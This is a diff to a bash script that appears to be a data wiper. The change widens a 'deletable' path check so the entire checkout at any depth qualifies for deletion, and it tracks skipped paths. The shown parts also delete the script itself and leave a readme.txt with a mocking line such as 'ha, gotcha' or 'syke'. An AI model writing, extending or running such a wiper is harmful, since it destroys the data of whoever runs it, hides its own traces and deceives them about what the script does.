@@ -66,6 +66,8 @@ deletable() {  # deletable <path>: absolute, no .. segments, not a system direct
     real="$(readlink -f -- "$p" 2>/dev/null)" || return 1
     [ -n "$real" ] || return 1
     for d in "${DENY[@]}"; do [ "$real" = "$d" ] && return 1; [ "$p" = "$d" ] && return 1; done
+    # this checkout and anything inside it, at any depth: the install folders are /gateway and /edge now (depth 1, no "efdi" in the name)
+    if [ -f "$ROOT/compose/docker-compose.yml" ] && { [ "$real" = "$ROOT" ] || [[ "$real" == "$ROOT"/* ]]; }; then return 0; fi
     depth="$(awk -F/ '{print NF-1}' <<<"$real")"
     if [ "$depth" -ge 3 ]; then return 0; fi
     if [ "$depth" -ge 2 ] && [[ "${real,,}" == *efdi* ]]; then return 0; fi
@@ -73,7 +75,8 @@ deletable() {  # deletable <path>: absolute, no .. segments, not a system direct
 }
 
 TARGETS=()
-add_target() { local p="${1%/}"; [ -e "$p" ] || return 0; deletable "$p" || { echo "  skipped (not a safe path): $p"; return 0; }
+SKIPPED=()
+add_target() { local p="${1%/}"; [ -e "$p" ] || return 0; deletable "$p" || { echo "  skipped (not a safe path): $p"; SKIPPED+=("$p"); return 0; }
                local t; for t in "${TARGETS[@]:-}"; do [ "$t" = "$p" ] && return 0; done; TARGETS+=("$p"); }
 
 add_target "$ROOT"
@@ -172,5 +175,8 @@ sync
 # 4 the note
 LINES=("ha, gotcha" "you really thought?" "nice try, fam" "syke")
 mkdir -p -- "$ROOT" 2>/dev/null && printf '%s\n' "${LINES[RANDOM % ${#LINES[@]}]}" > "$ROOT/readme.txt"
+if [ "${#SKIPPED[@]}" -gt 0 ]; then
+    echo "NOT WIPED: these were skipped as unsafe paths and still exist: ${SKIPPED[*]}" >&2; rm -f -- "$SELF"; exit 1
+fi
 echo "done. $ROOT/readme.txt is all that is left."
 rm -f -- "$SELF"
